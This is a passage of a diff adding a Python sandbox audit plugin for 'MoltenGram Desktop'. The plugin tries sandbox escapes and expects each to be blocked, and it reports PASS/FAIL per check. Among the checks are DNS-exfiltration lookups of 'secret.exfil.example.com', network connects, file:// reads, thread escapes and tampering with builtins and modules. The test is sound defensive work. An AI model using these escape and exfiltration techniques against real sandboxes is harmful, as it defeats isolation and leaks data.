+        ("Process", "os.spawnl", _wrap_single(lambda: os.spawnl(os.P_WAIT, "/bin/true", "true"), "os.spawnl")),
+        ("Native", "ctypes CDLL/pythonapi/memory peek", _chk_ctypes),
+        ("Native", "Sealed native/process module imports", _chk_sealed_imports),
+        ("Process", "pty.spawn", _chk_pty),
+        ("Native", "multiprocessing.Process & native .so load", _chk_mp_and_so),
+        # C. Network & DNS (10 checks)
+        ("Network", "socket.socket.connect & connect_ex", lambda: _expect_all_blocked([
+            ("connect", _sock_connect),
+            ("connect_ex", _sock_connect_ex),
+        ])),
+        ("Network", "socket.create_connection", _wrap_single(
+            lambda: socket.create_connection(("example.com", 80), timeout=0.2), "create_connection")),
+        ("Network", "socket.socket.sendto (UDP)", _wrap_single(_sock_sendto, "sendto")),
+        ("Network", "socket.socket.bind", _wrap_single(_sock_bind, "bind")),
+        ("DNS", "socket.getaddrinfo (DNS exfil)", _wrap_single(
+            lambda: socket.getaddrinfo("secret.exfil.example.com", 443), "getaddrinfo")),
+        ("DNS", "socket.gethostbyname (DNS exfil)", _wrap_single(
+            lambda: socket.gethostbyname("secret.exfil.example.com"), "gethostbyname")),
+        ("DNS", "socket.gethostbyname_ex (DNS exfil)", _wrap_single(
+            lambda: socket.gethostbyname_ex("secret.exfil.example.com"), "gethostbyname_ex")),
+        ("DNS", "socket.getnameinfo (reverse DNS)", _wrap_single(
+            lambda: socket.getnameinfo(("8.8.8.8", 53), 0), "getnameinfo")),
+        ("DNS", "socket.getfqdn & gethostname", lambda: _expect_all_blocked([
+            ("getfqdn", lambda: socket.getfqdn("8.8.8.8")),
+            ("getfqdn()", lambda: socket.getfqdn()),
+            ("gethostname", lambda: socket.gethostname()),
+        ])),
+        ("Network", "urllib, http.client & webbrowser.open", lambda: _expect_all_blocked([
+            ("urllib.urlopen", lambda: urllib.request.urlopen("https://example.com", timeout=0.2)),
+            ("urllib.file", lambda: urllib.request.urlopen("file://" + tdata_file, timeout=0.2)),
+            ("http.client", _http_conn),
+            ("webbrowser.open", lambda: webbrowser.open("https://example.com")),
+        ])),
+        # D. Thread & Async Escape (5 checks)
+        ("Thread", "threading.Thread (incl. zero-frame target)", _chk_thread_escape),
+        ("Thread", "Nested grandchild threading.Thread", _chk_grandchild_thread),
+        ("Thread", "threading.Timer escape", _chk_timer_thread),
+        ("Thread", "_thread.start_new_thread escape", _chk_lowlevel_thread),
+        ("Thread", "ThreadPoolExecutor worker inheritance", _chk_threadpool),
+        # E. Engine Integrity & Tampering (8 checks)
+        ("Integrity", "Immutable frozenset / MappingProxyType tables", _chk_immutable_tables),
+        ("Integrity", "sys.modules tampering & reload block", _chk_sys_modules_tamper),
+        ("Integrity", "Engine module attribute & __dict__ overwrite", _chk_module_attr_tamper),
+        ("Integrity", "__builtins__ tampering", _chk_builtins_tamper),
+        ("Integrity", "pathlib.Path subclass spoof", _chk_path_subclass_spoof),
+        ("Integrity", "sys._getframe / inspect / gc / __closure__", _chk_introspection),
+        ("Integrity", "Forged thread-local & stack context clear", _chk_forged_threadlocal_clear),
+        ("Integrity", "Native bridge & host self-escalation (0/7)", _chk_native_and_host_escalation),
+        # F. Positive Compatibility at 0/7 (4 checks)
+        ("Compat", "Own .data & .cache R/W + resolve", _chk_compat_own_data),
+        ("Compat", "Pure-Python stdlib (json/math/re/datetime)", _chk_compat_stdlib),
+        ("Compat", "Read-only in-memory peer_info cache (0/7)", _chk_compat_peer_cache),
+        ("Compat", "Own settings JSON & sqlite3(':memory:')", _chk_compat_own_settings_and_mem_sqlite),
+    ]
+
+    results: List[Dict[str, Any]] = []
+    for idx, (category, name, fn) in enumerate(checks, start=1):
+        try:
+            status, detail = fn()
+        except BaseException as exc:
+            tail = traceback.format_exc().strip().splitlines()[-1]
+            status, detail = "FAIL", f"unhandled {type(exc).__name__}: {exc} ({tail})"
+        results.append(AuditResult(idx, category, name, status, detail).to_dict())
+    return results
+
+
+class MoltenGramDesktopSandboxAuditPlugin(BasePlugin):
+    """Desktop BasePlugin wrapper for interactive inspection inside MoltenGram Desktop."""
+
+    def __init__(self) -> None:
+        super().__init__()
+        self._results: List[Dict[str, Any]] = []
+        self._last_run: float = 0.0
+
+    def on_plugin_load(self) -> None:
+        self.log("[SandboxAudit] Loaded (72-check 0/7 audit plugin ready).")
+
+    def on_plugin_unload(self) -> None:
+        self.log("[SandboxAudit] Unloaded.")
+
+    def run_desktop_audit(self, ctx: Dict[str, Any]) -> List[Dict[str, Any]]:
+        self._results = run_audit(ctx)
+        self._last_run = time.time()
+        passed = sum(1 for r in self._results if r["status"] == "PASS")
+        self.log(f"[SandboxAudit] Result: {passed}/{len(self._results)} PASS")
+        return self._results
